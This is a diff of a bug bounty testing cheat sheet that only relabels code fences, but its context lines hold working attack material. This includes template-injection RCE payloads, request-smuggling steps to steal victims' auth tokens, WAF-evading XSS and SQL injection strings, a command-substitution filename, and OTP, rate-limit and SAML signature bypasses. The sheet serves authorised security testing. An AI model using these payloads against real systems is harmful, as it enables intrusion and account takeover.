@@ -419,7 +419,7 @@ test`id`.jpg
 
 ### Universal Probe (send all, observe which evaluate)
 
-```
+```text
 {{7*7}}        → 49 = Jinja2 (Python) or Twig (PHP)
 ${7*7}         → 49 = Freemarker (Java) or Spring EL
 <%= 7*7 %>     → 49 = ERB (Ruby) or EJS (Node.js)
@@ -448,7 +448,7 @@ ${"freemarker.template.utility.Execute"?new()("id")}  → Freemarker RCE
 
 **Freemarker (Java):**
 
-```
+```text
 ${"freemarker.template.utility.Execute"?new()("id")}
 <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
 ```
@@ -476,7 +476,7 @@ __${T(java.lang.Runtime).getRuntime().exec("id")}__::.x
 
 ### Where to Test
 
-```
+```text
 Name/bio/username fields, email subject templates, invoice/PDF generators,
 URL path parameters reflected in page, error messages, search query reflections,
 HTTP headers that appear in rendered responses, notification templates
@@ -531,7 +531,7 @@ Transfer-Encoding
 
 ### H2.CL — HTTP/2 front-end with Content-Length injection
 
-```
+```text
 # In Burp Repeater, switch to HTTP/2
 # Add Content-Length header manually (not auto-set by HTTP/2)
 # Front-end ignores CL (HTTP/2 uses :content-length pseudo-header)
@@ -540,7 +540,7 @@ Transfer-Encoding
 
 ### Detection (Burp)
 
-```
+```text
 1. Install HTTP Request Smuggler extension
 2. Right-click request → Extensions → HTTP Request Smuggler → Smuggle probe
 3. All four probe types automatically sent
@@ -549,7 +549,7 @@ Transfer-Encoding
 
 ### Impact Chain
 
-```
+```text
 Basic desync          → Capture victim's next request → Read their auth token
 + Admin user traffic  → Access admin as victim
 + Cache poisoning     → Stored XSS at scale for all users
@@ -732,7 +732,7 @@ curl --resolve "$TARGET:443:<origin-ip>" "https://$TARGET/admin"
 
 ### Bypass Decision Tree
 
-```
+```text
 Got 403?
 ├── Run /bypass-403 <url>           (17 headers + 15 paths + 6 methods = 38 probes)
 │   ├── Hit → escalate the endpoint (may be Security Misconfiguration finding)
@@ -755,7 +755,7 @@ WAFs use tokenizers that split on operators/delimiters. Injecting garbage
 between tokens breaks the token stream while the backend parser ignores the
 noise:
 
-```
+```html
 <script>+-+-1-+-+alert(1)+-+-</script>
 <BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=alert(1)>
 /?id=1+un/**/ion+sel/**/ect+1,2--
@@ -854,7 +854,7 @@ IP, but now the backend has no IP to check.
 
 **Standard hop-by-hop headers (strippable by listing in Connection:):**
 
-```
+```text
 Connection, Keep-Alive, Proxy-Authenticate, Proxy-Authorization,
 TE, Trailer, Transfer-Encoding
 
@@ -892,14 +892,14 @@ curl 'https://target.com/admin.php/index.php'
 
 **ModSecurity path confusion:**
 
-```
+```text
 /foo%3f';alert(1);foo=         # %3f = ?, confuses path parser
 /backup%2ebak                  # bypasses .bak extension block rule
 ```
 
 **Spring Boot suffix pattern match (< v5.3):**
 
-```
+```text
 /admin.anything               # matches /admin route (useSuffixPatternMatch=true)
 /admin.json
 /admin.html
@@ -909,7 +909,7 @@ curl 'https://target.com/admin.php/index.php'
 
 Counters are often keyed on exact URL. Small variations reset the counter:
 
-```
+```text
 /api/v1/login
 /api/v2/login          # different version → different counter key
 /api/v1/Login          # case variation
@@ -921,7 +921,7 @@ Counters are often keyed on exact URL. Small variations reset the counter:
 
 **Null byte / character variation for email-based counters:**
 
-```
+```text
 /reset-password?email=victim@test.com%00
 /reset-password?email=victim@test.com%0d
 /reset-password?email=victim%2b1@test.com    # Gmail ignores +alias
@@ -953,7 +953,7 @@ curl --http2-prior-knowledge -d @requests.txt https://target.com/api/otp
 
 **Timing exploitation:**
 
-```
+```text
 Window reset attack: burst requests timed to arrive just after rate-limit window resets
   → effectively doubles throughput (burst before reset + burst after)
 
@@ -1190,7 +1190,7 @@ ffuf -u "https://target.com/api/verify-otp" \
 
 ### Pattern 2: OTP Reuse (token not invalidated)
 
-```
+```text
 1. Request OTP → receive "123456"
 2. Submit OTP correctly → authenticated
 3. Log out
@@ -1201,7 +1201,7 @@ ffuf -u "https://target.com/api/verify-otp" \
 
 ### Pattern 3: Response Manipulation
 
-```
+```text
 Step 1: Enter wrong OTP → intercept response in Burp
 Step 2: Change: {"success": false, "message": "Invalid OTP"} → {"success": true}
 Step 3: Forward modified response → sometimes app trusts it and proceeds
@@ -1299,7 +1299,7 @@ asyncio.run(race())
 
 ### Attack 3: Signature Stripping
 
-```
+```text
 1. Capture SAMLResponse (base64 decode from browser)
 2. Remove or modify the <Signature> element entirely
 3. Change NameID to admin@company.com
@@ -1359,7 +1359,7 @@ gf cors         # CORS-related parameters
 
 Submitting these destroys your validity ratio. N/A hurts. Don't.
 
-```
+```text
 Missing CSP / HSTS / X-Frame-Options / other security headers
 Missing SPF / DKIM / DMARC
 GraphQL introspection alone (no auth bypass, no IDOR)
@@ -1414,7 +1414,7 @@ report A and say "could chain with B" — prove it.
 
 ## WORDLISTS (Installed in ~/wordlists/)
 
-```
+```text
 common.txt         # Common directories and files
 params.txt         # Parameter names (id, user_id, file, etc.)
 api-endpoints.txt  # API endpoint paths (/api/v1/users, etc.)
